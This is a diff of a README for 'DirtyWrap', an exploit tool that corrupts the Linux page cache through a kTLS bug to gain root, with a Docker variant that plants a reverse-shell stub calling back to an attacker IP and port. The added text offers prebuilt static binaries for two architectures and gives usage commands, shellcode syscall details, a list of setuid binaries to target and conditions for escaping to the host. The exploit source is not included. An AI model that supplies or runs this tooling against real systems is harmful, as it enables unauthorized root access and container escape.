@@ -2,42 +2,74 @@
 
 Page-cache corruption via the Linux kTLS software send path (`sk_msg_clone()`
 copy-cursor bug). C port of the original `DirtyWrap.py`, plus a container-escape
-variant.
+variant. Static binaries for **x86_64** and **AArch64** are built by GitHub
+Actions — see [Releases](../../releases) or the workflow artifacts.
 
 ## Files
 
 | File | What it is |
 |---|---|
 | `DirtyWrap.py` | Original Python proof of concept |
-| `DirtyWrap.c` | Direct C port, static binary |
+| `DirtyWrap.c` | C port, static binary, arch-aware shellcode |
 | `DirtyWrapDocker.c` | Container variant: corrupts a setuid binary and injects a reverse-shell stub |
 
-## Build
+## Build / downloads
 
-GitHub Actions (`.github/workflows/build.yml`) builds both statically and uploads
-them as the `dirtywrap-static-binaries` artifact on every push/PR.
+No local build needed: every push builds both architectures via
+`.github/workflows/build.yml` and uploads `dirtywrap-x86_64` and
+`dirtywrap-aarch64` artifacts. Pushing a `v*` tag also publishes all four
+binaries on a GitHub Release.
 
-Locally:
+Local build if wanted:
 
 ```sh
 gcc -static -O2 -Wall -Wextra -pthread -o DirtyWrap DirtyWrap.c
-gcc -static -O2 -Wall -Wextra -pthread -o DirtyWrapDocker DirtyWrapDocker.c
+aarch64-linux-gnu-gcc -static -O2 -Wall -Wextra -pthread -o DirtyWrap-arm64 DirtyWrap.c
+# same for DirtyWrapDocker.c
 ```
 
 ## Usage
 
 ```sh
-./DirtyWrap
+./DirtyWrap                     # no args -> /bin/su
+./DirtyWrap /path/to/binary     # argv[1] is the file whose page cache to overwrite
 ./DirtyWrapDocker [target] [attacker_ip] [attacker_port]
 ```
 
-With no target argument, `DirtyWrapDocker` auto-discovers and prints every
-reachable setuid ELF, tagging each `[HOST]` (bind-mounted from the host) or
-`[container]` (part of the image). It prefers a `[HOST]` target; if none exists
-it falls back to an image-local binary and says so explicitly. IP/port can also
-be set with `ATTACKER_IP` / `ATTACKER_PORT`.
+`DirtyWrapDocker` with no target also defaults to `/bin/su` when it is a
+reachable setuid ELF, otherwise auto-discovers and prints every reachable setuid
+ELF, tagging each `[HOST]` (bind-mounted from the host) or `[container]` (part
+of the image). IP/port can be set with `ATTACKER_IP` / `ATTACKER_PORT`
+(default `127.0.0.1:4444`).
 
-Defaults: `127.0.0.1:4444`; original fallback target `/host/usr/bin/su`.
+Architectures: x86_64 uses `setuid(105)/execve(59)` and
+`socket/connect/dup2` syscalls; AArch64 uses `setuid(146)/execve(221)` and
+`socket(198)/connect(203)/dup3(24)`. Both stubs were assembled and the embedded
+bytes verified byte-for-byte.
+
+## Does it work with setuid binaries other than `su`?
+
+Yes. Any of these work as the overwritten target:
+
+- `/usr/bin/sudo`, `/usr/bin/passwd`, `/usr/bin/mount`, `/usr/bin/umount`,
+  `/usr/bin/pkexec`, `/usr/bin/chfn`, `/usr/bin/chsh`, `/usr/bin/gpasswd`,
+  `/usr/bin/newgrp`, `/usr/bin/chage`, `/usr/bin/su`, `/bin/su`, and similar.
+- Any root-owned setuid ELF you can `open(O_RDONLY)` — write permission is not
+  needed because the corruption happens in the shared page cache.
+
+Conditions:
+
+- It must be an **ELF64** executable (little-endian), not a shell script or a
+  symlink to a non-ELF interpreter.
+- It must be genuinely setuid-root; otherwise the stub runs with your uid.
+- Non-PIE (`ET_EXEC`) binaries are supported: the tool parses the program
+  headers and maps `e_entry` (a virtual address) through the containing
+  `PT_LOAD` to the correct file offset. The old Python version assumed
+  `e_entry == file offset`, which only held for PIE binaries.
+- The stub overwrites only up to a page boundary and iterates, so a 168-byte
+  AArch64 reverse-shell stub works as well as the 34/52-byte exec stubs.
+- IMA/EVM signature enforcement or a vendor-specific integrity check on that
+  binary would defeat the modification.
 
 ## What is reachable inside a *default* Docker container
 
@@ -54,8 +86,7 @@ Verified against Docker's default seccomp profile and mount behaviour:
 - **Default bind mounts:** only `/etc/hosts`, `/etc/hostname`,
   `/etc/resolv.conf`. None are executables, so they are not useful targets.
 - **No host root filesystem by default.** The only setuid binaries reachable
-  are the image's own (`/usr/bin/su`, `sudo`, `mount`, `passwd`, `pkexec`,
-  `chfn`, `chsh`, ...). Corrupting those escalates to root *inside the
+  are the image's own. Corrupting those escalates to root *inside the
   container*, not to the host.
 
 For a genuine host escape you must add one of:
